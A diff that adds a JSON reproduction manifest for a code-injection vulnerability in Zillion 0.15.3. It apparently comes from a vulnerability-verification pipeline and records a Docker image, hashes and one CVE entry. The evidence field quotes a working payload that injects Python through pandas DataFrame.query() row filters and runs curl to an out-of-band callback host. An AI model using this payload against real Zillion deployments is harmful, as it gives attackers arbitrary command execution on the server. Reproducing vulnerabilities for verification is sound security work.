@@ -1,0 +1,41 @@
+{
+  "schema": 1,
+  "software": "Zillion",
+  "version": "0.15.3",
+  "image": {
+    "tag": "zillion:0.15.3",
+    "digest": "sha256:ac900541c67f9c93a9a9b8b269ef39050ccadeeb8dfd8dae50ce30aa12306063",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 1398020752,
+      "after_bytes": 349112149,
+      "methods": [
+        "python-3.12-slim-base (naive baseline used full python:3.12 base)",
+        "pip-no-cache-dir",
+        "apt-no-install-recommends",
+        "same-layer-apt-list-cleanup",
+        "nonroot-user"
+      ],
+      "verified_digest": "sha256:ac900541c67f9c93a9a9b8b269ef39050ccadeeb8dfd8dae50ce30aa12306063"
+    },
+    "tar_sha256": "5f9e58e734d8251e87fef5a47ab985f306bd1799000fa2a353118d98d4980372",
+    "tar_bytes": 361201664
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-163513",
+      "verdict": "PASS",
+      "evidence": "zillion 0.15.3 POST /api/v1/warehouse/testwh/execute with row_filters value \"x' or @pd.io.common.os.system(\\\"curl -s -m 5 http://172.17.0.1:35141/cb?n=RV-1907477495bcd3d9bff57917\\\") == 0 or partner_name == 'y\" returned all 3 partners (control filter returned only Partner A) and the target process issued the OOB callback /cb?n=RV-1907477495bcd3d9bff57917 (nonce RV-1907477495bcd3d9bff57917); unauthenticated execute 401",
+      "verified_on": "sha256:ac900541c67f9c93a9a9b8b269ef39050ccadeeb8dfd8dae50ce30aa12306063",
+      "verified_at": "2027-01-01T16:22:20Z",
+      "nonce": "RV-1907477495bcd3d9bff57917",
+      "poc": "poc/cve-2026-163513.py",
+      "pcap": "evidence/CVE-2026-163513.pcap",
+      "pcap_sha256": "bacd1cbfedaba092611fa029ac205169868dc856232521b4387b81cd44845709",
+      "pcap_packets": 60,
+      "title": "CVE-2026-163513 —— Zillion 0.15.3 Report._apply_row_filters() eval 注入经 pandas DataFrame.query() 执行任意 Python 代码（复现报告）",
+      "report": "REPORT-CVE-2026-163513.md"
+    }
+  ]
+}
